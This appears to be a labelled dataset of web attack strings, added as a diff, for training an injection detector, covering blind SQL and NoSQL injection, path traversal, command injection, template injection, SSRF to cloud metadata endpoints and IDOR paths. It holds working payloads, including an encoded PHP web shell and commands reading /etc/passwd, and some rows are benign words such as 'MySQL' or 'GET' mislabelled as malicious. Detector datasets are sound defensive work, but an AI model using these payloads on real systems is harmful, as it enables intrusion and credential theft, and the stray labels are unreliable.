+{"text": "1 AND 1=1", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1') AND 1=1--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1')) AND 1=1--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND 'a'='a", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1 AND 1=1--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "MySQL", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND SLEEP(3)--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND SLEEP(3)#", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1') AND SLEEP(3)--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND IF(1=1,SLEEP(3),0)--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND BENCHMARK(5000000,SHA1('test'))--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "PostgreSQL", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND pg_sleep(3)--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1'; SELECT pg_sleep(3)--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1') AND pg_sleep(3)--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "MSSQL", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1'; WAITFOR DELAY '0:0:3'--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1') WAITFOR DELAY '0:0:3'--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1'; IF (1=1) WAITFOR DELAY '0:0:3'--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "SQLite", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND 1=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(500000000/2))))--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' OR 1=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(250000000))))--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "Oracle", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND DBMS_PIPE.RECEIVE_MESSAGE('a',3)--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "email", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "$ne", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "password", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "$gt", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "$regex", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "admin", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": ".*", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "$nin", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "username", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "user", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "';return true;var a='", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "1;return true;var a=", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "a]||1==1//", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "';return(true);var a='", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "0;return true", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "$exists", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "^a", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "$not", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "$where", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "1==1", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "[$ne]", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "[$gt]", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "[$regex]", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "[$exists]", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "true", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "[$nin][]", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "1", "label": "nosqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-943", "owasp_category": "A03:2021 - Injection"}
+{"text": "php://filter/convert.base64-encode/resource=index", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "php://filter/convert.base64-encode/resource=config", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "php://filter/read=string.rot13/resource=index.php", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "php://input", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOyA/Pg==", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "expect://id", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "../../../../../../etc/passwd", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "../../../../../../../etc/passwd", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "....//....//....//....//etc/passwd", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "..%252f..%252f..%252f..%252fetc/passwd", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "..%c0%af..%c0%af..%c0%afetc/passwd", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "....\\\\....\\\\....\\\\etc/passwd", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/etc/passwd", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/etc/shadow", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/etc/hosts", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/proc/self/environ", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/proc/version", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/proc/self/cmdline", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "../../../../../../var/log/apache2/access.log", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "../../../../../../var/log/auth.log", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "..\\\\..\\\\..\\\\..\\\\windows\\\\win.ini", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "..\\\\..\\\\..\\\\..\\\\windows\\\\system32\\\\drivers\\\\etc\\\\hosts", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "....\\\\....\\\\....\\\\windows\\\\win.ini", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "C:\\\\windows\\\\win.ini", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "../../../../../../etc/passwd%00", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "../../../../../../etc/passwd%00.html", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "../../../../../../etc/passwd%00.jpg", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "..%00/..%00/..%00/etc/passwd", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "..%0d/..%0d/..%0d/etc/passwd", "label": "lfi", "malicious": 1, "severity": "high", "cwe_id": "CWE-22", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "; ping -c 3 127.0.0.1", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": "| ping -c 3 127.0.0.1", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": "$(ping -c 3 127.0.0.1)", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": "`ping -c 3 127.0.0.1`", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": "; curl http://127.0.0.1:9999", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": "| wget http://127.0.0.1:9999", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": "; sleep 3", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": "| sleep 3", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": "$(sleep 3)", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": "`sleep 3`", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": "; sleep${IFS}3", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": "%0asleep 3", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": "%0asleep${IFS}3", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": "&& sleep 3", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": "|| sleep 3", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": "sleep 3", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": ";%20sleep%203", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": "& ping -n 4 127.0.0.1", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": "| timeout 3", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": "& timeout /T 3", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": ";cat${IFS}/etc/passwd", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": ";cat$IFS/etc/passwd", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": ";$(printf '\\x63\\x61\\x74 /etc/passwd')", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": ";c'a't /etc/passwd", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": ";c\"a\"t /etc/passwd", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": ";`echo cat` /etc/passwd", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": ";cat /etc/pass??", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": ";cat /etc/pass*", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": ";/b'i'n/cat /etc/passwd", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": ";/b\"i\"n/cat /etc/passwd", "label": "cmdi", "malicious": 1, "severity": "critical", "cwe_id": "CWE-78", "owasp_category": "A03:2021 - Injection"}
+{"text": "{{7*7}}", "label": "ssti", "malicious": 1, "severity": "critical", "cwe_id": "CWE-1336", "owasp_category": "A03:2021 - Injection"}
+{"text": "{{7*'7'}}", "label": "ssti", "malicious": 1, "severity": "critical", "cwe_id": "CWE-1336", "owasp_category": "A03:2021 - Injection"}
+{"text": "{{config}}", "label": "ssti", "malicious": 1, "severity": "critical", "cwe_id": "CWE-1336", "owasp_category": "A03:2021 - Injection"}
+{"text": "{{self.__class__}}", "label": "ssti", "malicious": 1, "severity": "critical", "cwe_id": "CWE-1336", "owasp_category": "A03:2021 - Injection"}
+{"text": "{{request.application.__globals__}}", "label": "ssti", "malicious": 1, "severity": "critical", "cwe_id": "CWE-1336", "owasp_category": "A03:2021 - Injection"}
+{"text": "{{dump(app)}}", "label": "ssti", "malicious": 1, "severity": "critical", "cwe_id": "CWE-1336", "owasp_category": "A03:2021 - Injection"}
+{"text": "${7*7}", "label": "ssti", "malicious": 1, "severity": "critical", "cwe_id": "CWE-1336", "owasp_category": "A03:2021 - Injection"}
+{"text": "${3+3}", "label": "ssti", "malicious": 1, "severity": "critical", "cwe_id": "CWE-1336", "owasp_category": "A03:2021 - Injection"}
+{"text": "<%= 7*7 %>", "label": "ssti", "malicious": 1, "severity": "critical", "cwe_id": "CWE-1336", "owasp_category": "A03:2021 - Injection"}
+{"text": "<%= system('echo test') %>", "label": "ssti", "malicious": 1, "severity": "critical", "cwe_id": "CWE-1336", "owasp_category": "A03:2021 - Injection"}
+{"text": "#{7*7}", "label": "ssti", "malicious": 1, "severity": "critical", "cwe_id": "CWE-1336", "owasp_category": "A03:2021 - Injection"}
+{"text": "#{3*3}", "label": "ssti", "malicious": 1, "severity": "critical", "cwe_id": "CWE-1336", "owasp_category": "A03:2021 - Injection"}
+{"text": "{7*7}", "label": "ssti", "malicious": 1, "severity": "critical", "cwe_id": "CWE-1336", "owasp_category": "A03:2021 - Injection"}
+{"text": "{php}echo 'test';{/php}", "label": "ssti", "malicious": 1, "severity": "critical", "cwe_id": "CWE-1336", "owasp_category": "A03:2021 - Injection"}
+{"text": "{{7|add:7}}", "label": "ssti", "malicious": 1, "severity": "critical", "cwe_id": "CWE-1336", "owasp_category": "A03:2021 - Injection"}
+{"text": "{{#with 'hello'}}{{this}}{{/with}}", "label": "ssti", "malicious": 1, "severity": "critical", "cwe_id": "CWE-1336", "owasp_category": "A03:2021 - Injection"}
+{"text": "${T(java.lang.Runtime).getRuntime()}", "label": "ssti", "malicious": 1, "severity": "critical", "cwe_id": "CWE-1336", "owasp_category": "A03:2021 - Injection"}
+{"text": "http://169.254.169.254/latest/meta-data/", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://169.254.169.254/latest/user-data/", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://169.254.169.254/latest/meta-data/iam/security-credentials/", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://metadata.google.internal/computeMetadata/v1/", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://metadata.google.internal/computeMetadata/v1/project/project-id", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://169.254.169.254/metadata/instance?api-version=2021-02-01", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://169.254.169.254/metadata/v1.json", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://127.0.0.1", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://localhost", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://[::1]", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://0x7f000001", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://2130706433", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://0177.0.0.1", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://127.1", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://0.0.0.0", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://127.0.0.1:22", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://127.0.0.1:3306", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://127.0.0.1:6379", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://127.0.0.1:27017", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://10.0.0.1", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://192.168.1.1", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://172.16.0.1", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://evil.com", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "https://attacker.example.com", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "//evil.com", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "/\\evil.com", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://localhost:22", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://127.0.0.1:3000", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://evil.com%00.example.com", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://evil.com?.example.com", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "http://evil.com#.example.com", "label": "ssrf", "malicious": 1, "severity": "high", "cwe_id": "CWE-918", "owasp_category": "A10:2021 - SSRF"}
+{"text": "/api/Users/{id}", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/api/Users/{id}/profile", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/api/Feedbacks/{id}", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/api/BasketItems/{id}", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/api/Cards/{id}", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/api/Deliverys/{id}", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/api/Addresss/{id}", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/api/Orders/{id}", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/api/Recycles/{id}", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/rest/basket/{id}", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/rest/order-history/{id}", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/api/Complaints/{id}", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/api/Quantitys/{id}", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/profile/{id}", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/user/{id}", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/account/{id}", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/order/{id}", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/invoice/{id}", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "/download/{id}", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "GET", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "PUT", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "DELETE", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "PATCH", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "id", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "user_id", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "userId", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "uid", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "account_id", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
+{"text": "accountId", "label": "idor", "malicious": 1, "severity": "medium", "cwe_id": "CWE-639", "owasp_category": "A01:2021 - Broken Access Control"}
